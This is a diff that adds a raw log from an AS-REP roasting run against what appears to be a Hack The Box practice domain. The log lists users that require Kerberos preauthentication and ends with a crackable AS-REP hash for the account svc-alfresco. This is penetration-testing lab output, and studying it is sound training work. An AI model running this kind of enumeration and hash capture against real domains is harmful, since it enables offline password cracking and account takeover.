@@ -1,0 +1,20 @@
+[*] Getting TGT for Administrator
+[-] User Administrator doesn't have UF_DONT_REQUIRE_PREAUTH set
+
+[*] Getting TGT for andy
+[-] User andy doesn't have UF_DONT_REQUIRE_PREAUTH set
+
+[*] Getting TGT for lucinda
+[-] User lucinda doesn't have UF_DONT_REQUIRE_PREAUTH set
+
+[*] Getting TGT for mark
+[-] User mark doesn't have UF_DONT_REQUIRE_PREAUTH set
+
+[*] Getting TGT for santi
+[-] User santi doesn't have UF_DONT_REQUIRE_PREAUTH set
+
+[*] Getting TGT for sebastien
+[-] User sebastien doesn't have UF_DONT_REQUIRE_PREAUTH set
+
+[*] Getting TGT for svc-alfresco
+$krb5asrep$23$svc-alfresco@HTB:c213afe360b7bcbf08a522dcb423566c$d849f59924ba2b5402b66ee1ef332c2c827c6a5f972c21ff329d7c3f084c8bc30b3f9a72ec9db43cba7fc47acf0b8e14c173b9ce692784b47ae494a4174851ae3fcbff6f839c833d3740b0e349f586cdb2a3273226d183f2d8c5586c25ad350617213ed0a61df199b0d84256f953f5cfff19874beb2cd0b3acfa837b1f33d0a1fc162969ba335d1870b33eea88b510bbab97ab3fec9013e33e4b13ed5c7f743e8e74eb3159a6c4cd967f2f5c6dd30ec590f63d9cc354598ec082c02fd0531fafcaaa5226cbf57bfe70d744fb543486ac2d60b05b7db29f482355a98aa65dff2f
